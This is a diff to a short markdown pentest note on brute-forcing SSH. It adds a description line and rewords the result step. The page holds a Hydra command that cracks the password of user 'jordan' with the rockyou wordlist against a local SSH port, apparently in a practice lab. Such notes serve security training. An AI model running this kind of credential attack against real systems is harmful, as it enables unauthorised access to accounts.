@@ -1,5 +1,6 @@
 ---
 icon: terminal
+description: SSH brute force testing with Hydra against fixed usernames and wordlists.
 ---
 
 # SSH - Brute Force Attack
@@ -10,7 +11,7 @@ icon: terminal
 hydra -l jordan -P /path/to/wordlists/rockyou.txt ssh://127.0.0.1 -s 2222 -t 15
 ```
 
-2. Pwned : )
+2. Valid credentials are found.
 
 <figure><img src="../../.gitbook/assets/Pasted image 20230809191938.png" alt=""><figcaption></figcaption></figure>
 
